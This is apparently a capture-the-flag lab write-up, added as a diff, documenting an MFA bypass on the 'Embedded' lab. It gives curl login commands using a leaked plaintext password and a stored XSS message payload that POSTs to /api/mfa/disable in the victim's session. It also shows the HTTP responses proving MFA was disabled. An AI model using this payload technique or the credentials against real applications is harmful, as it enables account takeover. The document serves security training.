@@ -1,0 +1,54 @@
+Embedded (HackSmarter Labs) — Redacted Evidence: tommy MFA Bypass via Stored XSS
+=================================================================================
+
+Target: http://10.1.49.193:8080
+Source: lab console transcript, sanitized for public release.
+
+Credential testing with leaked password
+---------------------------------------
+Challenge-provided username list: usernames.txt (501 entries)
+Leaked password: cJ2yxWMs3XEHbO
+
+$ curl -s -c tcookies.txt -D - -o /dev/null \
+    -d 'username=tommy&password=cJ2yxWMs3XEHbO' \
+    http://10.1.49.193:8080/login
+HTTP/1.1 302 FOUND
+Location: /mfa
+Set-Cookie: session=eyJwcmVfbWZhX3VzZXJfaWQiOjJ9...; HttpOnly; Path=/
+
+GET /mfa returns a 6-digit TOTP form. The session is pre-MFA only
+(pre_mfa_user_id=2) and does not grant dashboard access.
+
+Stored message payload sent as brian
+------------------------------------
+POST /messages/send
+recipient=tommy
+body=<script>fetch("/api/mfa/disable",{method:"POST",credentials:"include"})</script>
+
+Response:
+HTTP/1.1 302 FOUND
+Location: /messages
+
+Result
+------
+After the message is delivered/rendered in tommy's session context, the
+/api/mfa/disable call executes with tommy's credentials and disables MFA.
+
+Re-test login as tommy:
+$ curl -s -c tcookies.txt -D - -o /dev/null \
+    -d 'username=tommy&password=cJ2yxWMs3XEHbO' \
+    http://10.1.49.193:8080/login
+HTTP/1.1 302 FOUND
+Location: /dashboard
+
+GET /dashboard as tommy:
+  Welcome back, tommy
+  Security Status: MFA is Disabled
+
+Notes
+-----
+- The leaked password is valid for tommy; MFA was the only barrier.
+- The message body is rendered as HTML and executes script in the recipient's
+  authenticated browser/session context, allowing the MFA-disable API call.
+- Session cookie values and pre-MFA tokens are redacted.
+- Attacker VPN/tunnel address is redacted as <ATTACKER_IP>.
